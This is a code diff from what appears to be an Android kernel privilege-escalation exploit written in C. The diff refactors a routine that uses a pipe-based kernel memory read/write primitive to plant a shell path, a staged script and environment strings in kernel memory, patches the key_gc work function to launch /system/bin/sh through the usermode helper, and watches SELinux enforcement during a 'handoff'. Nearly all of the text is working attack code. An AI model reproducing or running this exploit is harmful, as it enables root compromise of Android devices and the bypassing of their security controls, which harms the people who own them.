@@ -6119,11 +6119,6 @@ static int kdp_enforce_is_one(void)
     return n > 0 && b[0] == '1';
 }
 
-static int kdp_trigger(void)
-{
-    return umh_core_trigger_key_gc();
-}
-
 static int kdp_plant_once(unsigned long long target, int mode,
                           struct plant_res *res, unsigned char *raw)
 {
@@ -6145,13 +6140,14 @@ static int kdp_main(struct timer_profile *profile, unsigned char *raw)
     struct plant_res r;
     struct umh_core_facts core;
     struct umh_core_io io;
+    struct umh_core_params params;
     char err[256] = {0};
     char logbuf[16384];
     unsigned long long image_runtime, static_load, phys_slide;
     unsigned long long scratch_va, selinux_va;
     uint64_t path_va, script_va, envp_va;
-    int verified = 0, installed = 0, triggered = 0, summary = 0;
-    int log_n = 0;
+    int verified = 0, installed = 0, summary = 0;
+    int log_n = 0, erc;
     const char *log_path = g_kdp_log_file;
     static const char s_path[] = "/system/bin/sh";
     static const char s_env0[] = "PATH=/system/bin:/system/xbin:/vendor/bin";
@@ -6160,7 +6156,7 @@ static int kdp_main(struct timer_profile *profile, unsigned char *raw)
     static const char s_env3[] = "ANDROID_DATA=/data";
     static const char s_env4[] = "ANDROID_ROOT=/system";
 
-    if (!profile->umh.present)
+    if (!profile->umh_present)
     {
         logf("[-] kdp: profile has no usable key_gc host (key_gc missing or restorable=false)\n");
         return 1;
@@ -6280,20 +6276,17 @@ static int kdp_main(struct timer_profile *profile, unsigned char *raw)
     path_va = scratch_va + 0x400;
     script_va = scratch_va + 0x420;
     envp_va = scratch_va + 0x600;
+    io.ctx = prw;
+    io.read64 = kdp_io_read;
+    io.write64 = kdp_io_write;
     {
-        int ok = pipe_rw_write(prw, path_va, s_path, sizeof s_path) == 0 &&
-                 pipe_rw_write(prw, script_va, g_stage_script,
-                               strlen(g_stage_script) + 1) == 0 &&
-                 pipe_rw_write(prw, scratch_va + 0x440, s_env0,
-                               sizeof s_env0) == 0 &&
-                 pipe_rw_write(prw, scratch_va + 0x480, s_env1,
-                               sizeof s_env1) == 0 &&
-                 pipe_rw_write(prw, scratch_va + 0x4a0, s_env2,
-                               sizeof s_env2) == 0 &&
-                 pipe_rw_write(prw, scratch_va + 0x4c0, s_env3,
-                               sizeof s_env3) == 0 &&
-                 pipe_rw_write(prw, scratch_va + 0x4e0, s_env4,
-                               sizeof s_env4) == 0;
+        int ok = umh_core_write_cstr(&io, path_va, s_path) == 0 &&
+                 umh_core_write_cstr(&io, script_va, g_stage_script) == 0 &&
+                 umh_core_write_cstr(&io, scratch_va + 0x440, s_env0) == 0 &&
+                 umh_core_write_cstr(&io, scratch_va + 0x480, s_env1) == 0 &&
+                 umh_core_write_cstr(&io, scratch_va + 0x4a0, s_env2) == 0 &&
+                 umh_core_write_cstr(&io, scratch_va + 0x4c0, s_env3) == 0 &&
+                 umh_core_write_cstr(&io, scratch_va + 0x4e0, s_env4) == 0;
         uint64_t envp[6];
 
         envp[0] = scratch_va + 0x440;
@@ -6303,8 +6296,8 @@ static int kdp_main(struct timer_profile *profile, unsigned char *raw)
         envp[4] = scratch_va + 0x4e0;
         envp[5] = 0;
         for (int i = 0; i < 6 && ok; i++)
-            if (pipe_rw_write64(prw, envp_va + (unsigned)i * 8,
-                                envp[i]) != 0)
+            if (umh_core_write64_verified(&io, envp_va + (uint64_t)i * 8,
+                                          envp[i]) != 0)
                 ok = 0;
         if (!ok)
         {
@@ -6339,86 +6332,71 @@ static int kdp_main(struct timer_profile *profile, unsigned char *raw)
         return 1;
     }
 
-    memset(&core, 0, sizeof core);
-    core.exec_work = profile->umh.exec_work;
-    core.work_func = profile->umh.work_func;
-    core.sub_complete = profile->umh.sub_complete;
-    core.sub_path = profile->umh.sub_path;
-    core.sub_argv = profile->umh.sub_argv;
-    core.sub_envp = profile->umh.sub_envp;
-    core.sub_wait = profile->umh.sub_wait;
-    core.sub_init = profile->umh.sub_init;
-    core.sub_cleanup = profile->umh.sub_cleanup;
-    core.comp_task_list = profile->umh.comp_task_list;
-    core.host.symbol = profile->umh.host_symbol;
-    core.host.restorable = profile->umh.host_restorable;
-    for (int i = 0; i < 8; i++)
-    {
-        core.host.has[i] = profile->umh.host_has[i];
-        core.host.original[i] = profile->umh.host_original[i];
-    }
-    io.ctx = prw;
-    io.read64 = kdp_io_read;
-    io.write64 = kdp_io_write;
-    {
-        int qrc = umh_core_queue(&io, &core, image_runtime, path_va, path_va,
-                                 script_va, 0, scratch_va + 0x200,
-                                 scratch_va + 0x300, envp_va);
-
-        if (qrc != 0)
-        {
-            if (qrc == -2)
-                logf("[-] kdp: host not restorable; refusing before any host write\n");
-            else
-                logf("[-] kdp: host patch failed; restoring\n");
-            if (umh_core_restore(&io, &core, image_runtime) != 0)
-                park_forever("kdp host restore failed");
-            if (pipe_rw_restore(prw) != 0) park_forever("kdp restore failed");
-            return 1;
-        }
-    }
-    logf("[+] kdp: host=key_gc patched (work.func=%#llx)\n",
-         image_runtime + core.exec_work);
-
-    triggered = kdp_trigger();
-    if (triggered)
-    {
-        for (int i = 0; i < 600; i++)
-        {
-            {
-                /* Keep the last successful read: once the handoff core
-                 * restores enforcing, a later read of the helper's log file
-                 * can be denied and must not discard the summary line. */
-                char tmp[16384];
-                int tn = kdp_read_file(log_path, tmp, sizeof tmp);
-
-                if (tn > 0)
-                {
-                    memcpy(logbuf, tmp, (size_t)tn);
-                    log_n = tn;
-                }
-            }
-            if (log_n > 0 && strstr(logbuf, "HANDOFF-SUMMARY"))
-            {
-                summary = 1;
-                if (kdp_enforce_is_one()) break;
-            }
-            if (i == 100 && !summary)
-                logf("[i] kdp: waiting for the helper handoff\n");
-            usleep(100000);
-        }
-    }
-    if (umh_core_restore(&io, &core, image_runtime) != 0)
+    /* UMH driver owns queue + trigger + completion barrier + host restore:
+     * the host is restored BEFORE we poll for the handoff result. */
+    core = profile->umh;
+    memset(&params, 0, sizeof params);
+    params.text_base = image_runtime;
+    params.path = path_va;
+    params.arg0 = path_va;
+    params.arg1 = script_va;
+    params.arg2 = 0;
+    params.argv_alias = scratch_va + 0x200;
+    params.comp_alias = scratch_va + 0x300;
+    params.envp_alias = envp_va;
+    params.trigger = NULL;
+    params.trigger_ctx = NULL;
+    erc = umh_core_execute(&io, &core, &params);
+    if (erc == UMH_CORE_RESTORE_DIRTY)
     {
         logf("[-] kdp: host restore unverified; parking (reboot required)\n");
         park_forever("kdp host restore failed");
     }
+    if (erc == UMH_CORE_REFUSED)
+        logf("[-] kdp: host not restorable; refusing before any host write\n");
+    else if (erc == UMH_CORE_PATCH_FAILED)
+        logf("[-] kdp: host patch failed; restored\n");
+    else
+        logf("[+] kdp: host=key_gc patched (work.func=%#llx)\n",
+             image_runtime + core.exec_work);
+
     if (pipe_rw_restore(prw) != 0)
     {
         logf("[-] kdp: bufs restore failed; parking\n");
         for (;;) pause();
     }
+    if (erc != UMH_CORE_OK && erc != UMH_CORE_BARRIER_TIMEOUT)
+    {
+        if (erc == UMH_CORE_TRIGGER_FAILED)
+            logf("[-] kdp: key_gc trigger failed\n");
+        return 1;
+    }
     logf("[+] kdp: host restored, pipe bufs restored\n");
+
+    for (int i = 0; i < 600; i++)
+    {
+        {
+            /* Keep the last successful read: once the handoff core
+             * restores enforcing, a later read of the helper's log file
+             * can be denied and must not discard the summary line. */
+            char tmp[16384];
+            int tn = kdp_read_file(log_path, tmp, sizeof tmp);
+
+            if (tn > 0)
+            {
+                memcpy(logbuf, tmp, (size_t)tn);
+                log_n = tn;
+            }
+        }
+        if (log_n > 0 && strstr(logbuf, "HANDOFF-SUMMARY"))
+        {
+            summary = 1;
+            if (kdp_enforce_is_one()) break;
+        }
+        if (i == 100 && !summary)
+            logf("[i] kdp: waiting for the helper handoff\n");
+        usleep(100000);
+    }
     logf("[+] kdp: enforce=%d after handoff\n", kdp_enforce_is_one());
     if (log_n > 0)
         logf("[i] kdp: helper log:\n%s\n", logbuf);
